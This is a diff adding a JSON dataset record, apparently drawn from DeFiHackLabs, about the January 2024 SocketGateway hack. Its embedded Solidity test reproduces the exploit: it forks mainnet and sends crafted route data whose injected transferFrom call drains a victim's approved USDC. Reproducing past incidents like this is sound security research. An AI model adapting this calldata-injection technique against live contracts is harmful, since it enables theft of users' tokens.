@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20240101_socketgatewa",
+  "slug": "socketgateway_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "SocketGateway",
+  "attack_date": "2024-01-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:etherscan.io/address/0xCC5fDA5e3cA925bd0bb428C8b2669496eE43067e#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"../basetest.sol\";\nimport \"./../interface.sol\";\n\ninterface ISocketGateway {\n    function executeRoute(uint32 routeId, bytes calldata routeData) external payable returns (bytes memory);\n}\n\ninterface ISocketVulnRoute {\n    function performAction(\n        address fromToken,\n        address toToken,\n        uint256 amount,\n        address receiverAddress,\n        bytes32 metadata,\n        bytes calldata swapExtraData\n    ) external payable returns (uint256);\n}\n\n// @KeyInfo - Total Lost : ~3.3M US$\n// Attacker : https://etherscan.io/address/0x50DF5a2217588772471B84aDBbe4194A2Ed39066\n// Attack Contract : https://etherscan.io/address/0xf2D5951bB0A4d14BdcC37b66f919f9A1009C05d1\n// Created Attack Contract: https://etherscan.io/address/0xd2bc9A9c2C39B8693ED4B2b72469032E87ED7F4a\n// Vulnerable Contract : https://etherscan.io/address/0x3a23F943181408EAC424116Af7b7790c94Cb97a5 (the faulty route is vulnerable not the gateway itself)\n// Attack Tx : https://etherscan.io/tx/0xc6c3331fa8c2d30e1ef208424c08c039a89e510df2fb6ae31e5aa40722e28fd6\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0xCC5fDA5e3cA925bd0bb428C8b2669496eE43067e#code\n\n// @Analysis\n// Post-mortem :https://twitter.com/BeosinAlert/status/1747450173675196674\n// Twitter Guy : https://twitter.com/peckshield/status/1747353782004900274\n\n//In this example i didnt do a batch transferfrom for multiple target addresses,just did one for simplicity\ncontract SocketGatewayExp is BaseTestWithBalanceLog {\n    address _gateway = 0x3a23F943181408EAC424116Af7b7790c94Cb97a5;\n    address _usdc = 0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48;\n\n    address targetUser = 0x7d03149A2843E4200f07e858d6c0216806Ca4242;\n    uint32 routeId = 406; //Recently added vulnerable route id\n\n    ISocketGateway gateway = ISocketGateway(_gateway);\n    IERC20 USDC = IERC20(_usdc);\n\n    receive() external payable {}\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 19_021_453);\n        USDC.approve(_gateway, type(uint256).max);\n        fundingToken = _usdc;\n    }\n\n    function getCallData(address token, address user) internal view returns (bytes memory callDataX) {\n        require(IERC20(token).balanceOf(user) > 0, \"no amount of usdc for user\");\n        callDataX =\n            abi.encodeWithSelector(IERC20.transferFrom.selector, user, address(this), IERC20(token).balanceOf(user));\n    }\n\n    function getRouteData(address token, address user) internal view returns (bytes memory callDataX2) {\n        callDataX2 = abi.encodeWithSelector(\n            ISocketVulnRoute.performAction.selector,\n            token,\n            token,\n            0,\n            address(this),\n            bytes32(\"\"),\n            getCallData(_usdc, user)\n        );\n    }\n\n    function testExploit() public balanceLog {\n        gateway.executeRoute(routeId, getRouteData(_usdc, targetUser));\n        require(USDC.balanceOf(address(this)) > 0, \"no usdc gotten\");\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-01/SocketGateway_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/peckshield/status/1747353782004900274",
+      "https://twitter.com/BeosinAlert/status/1747450173675196674"
+    ]
+  }
+}
